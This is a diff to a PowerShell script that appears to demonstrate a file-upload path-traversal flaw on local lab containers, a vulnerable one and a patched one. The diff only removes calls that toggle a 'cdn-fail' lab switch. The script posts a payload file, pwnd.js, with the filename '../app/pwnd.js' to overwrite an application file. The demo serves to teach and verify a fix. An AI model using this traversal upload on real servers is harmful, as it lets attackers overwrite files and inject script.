@@ -9,7 +9,6 @@ $payloadPath = Join-Path $PSScriptRoot 'pwnd.js'
 # PHASE 1 — VULNERABLE :8080
 # ════════════════════════════════════════════════════════════════
 Write-Host "`n=== [1] VULNERABLE :8080 ===" -ForegroundColor Yellow
-Invoke-RestMethod -Method Post "http://127.0.0.1:8080/lab/cdn-fail?enabled=1" | Out-Null
 curl.exe -sS -X POST "http://127.0.0.1:8080/extensions" `
   -F "file=@$payloadPath;filename=../app/pwnd.js"
 Write-Host ""
@@ -35,7 +34,6 @@ Read-Host "`nPress ENTER to continue to the patched version"
 # PHASE 2 — PATCHED :8081
 # ════════════════════════════════════════════════════════════════
 Write-Host "`n=== [2] PATCHED :8081 (same payload) ===" -ForegroundColor Green
-Invoke-RestMethod -Method Post "http://127.0.0.1:8081/lab/cdn-fail?enabled=1" | Out-Null
 curl.exe -sS -X POST "http://127.0.0.1:8081/extensions" `
   -F "file=@$payloadPath;filename=../app/pwnd.js"
 Write-Host ""
@@ -55,9 +53,3 @@ Write-Host ""
 Write-Host "================================================================" -ForegroundColor Green
 Write-Host "  SAME UPLOAD, PATCHED CONTAINER: PAGE REMAINS UNMODIFIED" -ForegroundColor Green
 Write-Host "================================================================" -ForegroundColor Green
-
-# ════════════════════════════════════════════════════════════════
-# reset lab toggle for repeated runs
-# ════════════════════════════════════════════════════════════════
-Invoke-RestMethod -Method Post "http://127.0.0.1:8080/lab/cdn-fail?enabled=0" | Out-Null
-Invoke-RestMethod -Method Post "http://127.0.0.1:8081/lab/cdn-fail?enabled=0" | Out-Null
